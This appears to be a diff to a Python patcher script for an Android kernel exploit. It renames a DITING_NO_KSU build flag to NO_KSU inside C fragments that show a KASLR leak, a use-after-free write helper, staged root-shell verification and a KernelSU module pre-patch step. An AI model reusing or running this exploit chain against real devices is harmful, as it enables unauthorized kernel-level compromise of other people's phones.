@@ -756,7 +756,7 @@ AVC_PARENT = r'''    int avc_ok = 0;
     uint64_t avc_pending[8];
     int avc_pending_n = 0;
 
-#ifndef DITING_NO_KSU
+#ifndef NO_KSU
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
     if (ksu_preprepare_module(slide, syms) != 0)
         printf("[-] module pre-patch failed\n");
@@ -905,7 +905,7 @@ STEP6_OLD = r'''    /* 6. Hand the KSU stage its slide and symbol path; the comm
     }
 '''
 
-STEP6_NEW = r'''#ifndef DITING_NO_KSU
+STEP6_NEW = r'''#ifndef NO_KSU
     /* 6. Hand the KSU stage its slide and symbol path; the command pipe
      *    is dead after the domain move, so it is a file. */
     {
@@ -981,7 +981,7 @@ STEP9_NEW = r'''    /* 9. Wait (bounded) for the child's final shell proof to la
      *    opens cve99491.sh.out, so give it a larger window. */
     {
         int saw_final = 0;
-#ifdef DITING_NO_KSU
+#ifdef NO_KSU
         long dl = now_ms() + 30000;
 #else
         long dl = now_ms() + 180000;
@@ -1004,7 +1004,7 @@ STEP9_NEW = r'''    /* 9. Wait (bounded) for the child's final shell proof to la
             usleep(100000);
         }
         if (saw_final) {
-#ifdef DITING_NO_KSU
+#ifdef NO_KSU
             printf("[*] child final stage finished (ksu disabled)\n");
 #else
             printf("[*] child final stage finished (ksu enabled)\n");
@@ -1588,7 +1588,7 @@ static int direct_uaf_write_ex("""
     kchild = "    ksu_child_stage();\n"
     if text.count(kchild) != 1:
         die("ksu_child_stage call not found")
-    text = text.replace(kchild, "#ifndef DITING_NO_KSU\n" + kchild + "#endif\n")
+    text = text.replace(kchild, "#ifndef NO_KSU\n" + kchild + "#endif\n")
 
     # diting KSU symbol table / module defaults (REPORT section 6.3).
     syms_old = '"/data/local/tmp/ko-syms-5.15.178.txt"'
@@ -6205,7 +6205,7 @@ static int kaslr_leak_checked(unsigned long long *worker_out,
         return 1;
     printf("[+] stage 1/9 done: worker.func=%#llx slide=%#llx\\n",
            worker, slide);
-#ifndef DITING_NO_KSU
+#ifndef NO_KSU
     printf("[*] === stage 1b/9: module pre-patch gate ===\\n");
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
     if (ksu_preprepare_module(slide, syms) != 0) {
